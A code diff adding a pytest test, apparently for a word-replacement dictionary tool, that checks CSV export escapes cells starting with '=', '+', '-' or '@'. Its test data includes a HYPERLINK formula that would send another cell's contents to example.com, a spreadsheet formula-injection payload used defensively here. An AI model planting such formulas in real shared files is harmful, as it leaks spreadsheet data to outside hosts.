@@ -3,6 +3,8 @@ and taken out again, from invented data folders laid out as each app documents i
 
 from __future__ import annotations
 
+import csv
+import io
 import json
 import os
 import sqlite3
@@ -932,6 +934,21 @@ def test_the_dictionary_goes_out_and_comes_back_the_same(kind: str, tmp_path: Pa
     snippets = {"my address": "4 Invented Row\nLane;End"}
     out = read_file(tmp_path, f"words.{kind}", dictionary_file.write(words, snippets, kind))
     assert out.words | out.replacements == words and out.snippets == snippets
+
+
+def test_a_spreadsheet_works_nothing_out_in_a_dictionary_somebody_else_shared(
+    tmp_path: Path,
+) -> None:
+    web = '=HYPERLINK("https://example.com/?"&B2,"Totals")'
+    words = {"totals": web, "@ada": "Ada", "-rf": "-rf", "tick": "'", "said": "'=1", "o": "'tis"}
+    snippets = {"my list": "- one\n- two", "+one": "Me too"}
+    text = dictionary_file.write(words, snippets)
+    cells = [cell for row in csv.reader(io.StringIO(text)) for cell in row]
+    assert f"'{web}" in cells and not [cell for cell in cells if cell[:1] in tuple("=+-@")]
+    out = read_file(tmp_path, "words.csv", text)
+    assert out.words | out.replacements == words and out.snippets == snippets
+    # Another app's file is read as it is.
+    assert read_file(tmp_path, "a.csv", "heard,write\nx,'-y\n").replacements == {"x": "'-y"}
 
 
 @pytest.mark.parametrize(
